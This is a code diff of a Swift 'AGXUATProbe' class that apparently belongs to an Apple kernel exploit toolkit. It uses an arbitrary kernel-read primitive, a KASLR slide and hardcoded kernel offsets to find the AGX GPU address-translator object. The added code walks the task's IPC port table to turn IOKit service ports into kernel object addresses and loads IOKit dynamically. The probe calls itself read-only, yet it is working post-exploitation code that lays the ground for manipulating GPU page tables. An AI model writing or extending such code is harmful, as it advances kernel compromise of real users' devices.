@@ -1,5 +1,6 @@
 import Foundation
 import Metal
+import Darwin
 
 /// Read-only AGXUAT page-table probe.
 ///
@@ -36,6 +37,9 @@ final class AGXUATProbe {
         static let l2PtrsOff: UInt64         = 0x18
         static let l3PtrsOff: UInt64         = 0x30
         static let initializedByteOff: UInt64 = 0x160
+        static let featureFlag: UInt64       = 0xfffffff00ab0d0f0
+        static let acceleratorHolderOff: UInt64 = 0x2e8
+        static let holderTranslatorOff: UInt64 = 0x18
         static let markerA: UInt32           = 0xA6C0FFEE
         static let markerB: UInt32           = 0xB6C0FFEE
     }
@@ -66,6 +70,13 @@ final class AGXUATProbe {
     }
 
     private let emit: (String) -> Void
+
+    private typealias IOServiceMatchingFn = @convention(c) (UnsafePointer<CChar>) -> UnsafeMutableRawPointer?
+    private typealias IOServiceGetMatchingServiceFn = @convention(c) (UInt32, UnsafeMutableRawPointer?) -> UInt32
+
+    private var iokitHandle: UnsafeMutableRawPointer?
+    private var ioServiceMatching: IOServiceMatchingFn?
+    private var ioServiceGetMatchingService: IOServiceGetMatchingServiceFn?
 
     init(emit: @escaping (String) -> Void) {
         self.emit = emit
@@ -127,42 +138,32 @@ final class AGXUATProbe {
                     a.contents().load(as: UInt32.self),
                     b.contents().load(as: UInt32.self)))
 
-        // The AGX device init calls the singleton getter and stores the
-        // translator at AGXUnifiedAddressTranslator::gShared.
+        // The device-init branch in AGXAccelerator::start chooses between the
+        // singleton getter and a per-device factory based on a feature flag.
+        // Try both: the singleton global, then AGXAccelerator+0x2e8 -> +0x18.
+        let expected = (K.translatorVTable &+ slide) & K.ptrMask
+        emit(String(format: "expected vptr masked=0x%llx", expected))
+        let flagAddr = K.featureFlag &+ slide
+        emit(String(format: "feature flag @0x%llx = 0x%02x", flagAddr, UInt32(kread8(flagAddr))))
+
         let globalAddr = K.translatorSingleton &+ slide
-        var translator = kread64(globalAddr)
-        if translator == 0 {
-            usleep(100_000)
-            translator = kread64(globalAddr)
+        let singleton = kread64(globalAddr)
+        emit(String(format: "translator global @0x%llx = 0x%llx", globalAddr, singleton))
+
+        var found = validateTranslator(singleton, expected: expected, label: "singleton")
+        if found == nil {
+            found = locateViaIOKit(expected: expected)
         }
-        emit(String(format: "translator global @0x%llx = 0x%llx", globalAddr, translator))
-        guard translator != 0 else {
-            emit("ERROR: singleton is NULL — AGX translator may not be initialized")
+        guard let translator = found else {
+            emit("ERROR: no AGXUnifiedAddressTranslator (singleton and IOKit path)")
             emit("VERDICT: PROBE INCOMPLETE (no object; no writes)")
             return
         }
-        guard isKernelPtr(translator) else {
-            emit(String(format: "ERROR: translator 0x%llx is not a kernel pointer", translator))
-            emit("VERDICT: PROBE INCOMPLETE (bad object; no writes)")
-            return
-        }
-
-        let rawVptr = kread64(translator)
-        let masked = rawVptr & K.ptrMask
-        let expected = K.translatorVTable & K.ptrMask
-        let vptrOK = (masked == expected)
-        emit(String(format: "vptr raw=0x%llx masked=0x%llx expect=0x%llx %@",
-                    rawVptr, masked, expected, vptrOK ? "MATCH" : "MISMATCH"))
+        emit(String(format: "using translator=0x%llx", translator))
 
         let initByte = kread8(translator &+ K.initializedByteOff)
         let dummy = kread64(translator &+ K.dummyPTEOff)
         emit(String(format: "obj+0x160 init=%u dummyPTE(+0xb0)=0x%llx", UInt32(initByte), dummy))
-
-        guard vptrOK else {
-            emit("ERROR: object is not AGXUnifiedAddressTranslator — refusing to walk")
-            emit("VERDICT: PROBE INCOMPLETE (wrong object; no writes)")
-            return
-        }
 
         let infoA = walk("A", translator: translator, va: vaA)
         let infoB = walk("B", translator: translator, va: vaB)
@@ -218,6 +219,108 @@ final class AGXUATProbe {
         cb.commit()
         cb.waitUntilCompleted()
         return cb.status == .completed
+    }
+
+    // MARK: - translator lookup
+
+    private func validateTranslator(_ obj: UInt64, expected: UInt64, label: String) -> UInt64? {
+        guard isKernelPtr(obj) else {
+            if obj != 0 {
+                emit(String(format: "%@: 0x%llx not a kernel pointer", label, obj))
+            }
+            return nil
+        }
+        let raw = kread64(obj)
+        let masked = raw & K.ptrMask
+        emit(String(format: "%@: obj=0x%llx vptr=0x%llx masked=0x%llx %@",
+                    label, obj, raw, masked, masked == expected ? "MATCH" : "MISMATCH"))
+        return masked == expected ? obj : nil
+    }
+
+    private func locateViaIOKit(expected: UInt64) -> UInt64? {
+        guard loadIOKit() else {
+            emit("IOKit: unavailable")
+            return nil
+        }
+        let names = ["AGXAccelerator", "AGXG15Device", "AGXDevice", "IOGPU"]
+        for name in names {
+            guard let matching = name.withCString({ ioServiceMatching?($0) }) else {
+                continue
+            }
+            let service = ioServiceGetMatchingService?(0, matching) ?? 0
+            emit(String(format: "IOKit %@: service=0x%x", name, service))
+            guard service != 0 else { continue }
+            let kobj = resolvePort(service, label: name)
+            emit(String(format: "IOKit %@: kobj=0x%llx", name, kobj))
+            guard isKernelPtr(kobj) else { continue }
+            let holder = kread64(kobj &+ K.acceleratorHolderOff)
+            emit(String(format: "IOKit %@: holder(+0x2e8)=0x%llx", name, holder))
+            if isKernelPtr(holder) {
+                let inner = kread64(holder &+ K.holderTranslatorOff)
+                if let t = validateTranslator(inner, expected: expected,
+                                              label: "IOKit \(name) holder+0x18") {
+                    return t
+                }
+                if let t = validateTranslator(holder, expected: expected,
+                                              label: "IOKit \(name) holder") {
+                    return t
+                }
+            }
+            if let t = validateTranslator(kobj, expected: expected, label: "IOKit \(name) kobj") {
+                return t
+            }
+        }
+        return nil
+    }
+
+    private func resolvePort(_ name: UInt32, label: String) -> UInt64 {
+        guard off_task_itk_space != 0, off_ipc_space_is_table != 0,
+              off_ipc_entry_ie_object != 0, off_ipc_port_ip_kobject != 0,
+              sizeof_ipc_entry != 0 else {
+            emit("\(label): IPC offsets not initialized")
+            return 0
+        }
+        let task = ds_get_our_task()
+        guard isKernelPtr(task) else {
+            emit("\(label): bad task")
+            return 0
+        }
+        let space = kread64(task &+ UInt64(off_task_itk_space))
+        guard isKernelPtr(space) else {
+            emit(String(format: "%@: bad ipc_space=0x%llx", label, space))
+            return 0
+        }
+        let table = kread64(space &+ UInt64(off_ipc_space_is_table))
+        guard isKernelPtr(table) else {
+            emit(String(format: "%@: bad ipc_table=0x%llx", label, table))
+            return 0
+        }
+        let entry = table &+ UInt64(name) &* UInt64(sizeof_ipc_entry)
+        let object = kread64(entry &+ UInt64(off_ipc_entry_ie_object))
+        guard isKernelPtr(object) else {
+            emit(String(format: "%@: bad ipc_entry object=0x%llx", label, object))
+            return 0
+        }
+        return kread64(object &+ UInt64(off_ipc_port_ip_kobject))
+    }
+
+    private func loadIOKit() -> Bool {
+        if ioServiceMatching != nil { return true }
+        guard let handle = dlopen("/System/Library/Frameworks/IOKit.framework/IOKit", RTLD_NOW) else {
+            let err = dlerror().map { String(cString: $0) } ?? "unknown"
+            emit("IOKit: dlopen failed (\(err))")
+            return false
+        }
+        guard let m = dlsym(handle, "IOServiceMatching"),
+              let g = dlsym(handle, "IOServiceGetMatchingService") else {
+            emit("IOKit: dlsym failed")
+            _ = dlclose(handle)
+            return false
+        }
+        iokitHandle = handle
+        ioServiceMatching = unsafeBitCast(m, to: IOServiceMatchingFn.self)
+        ioServiceGetMatchingService = unsafeBitCast(g, to: IOServiceGetMatchingServiceFn.self)
+        return true
     }
 
     // MARK: - kernel read / walk
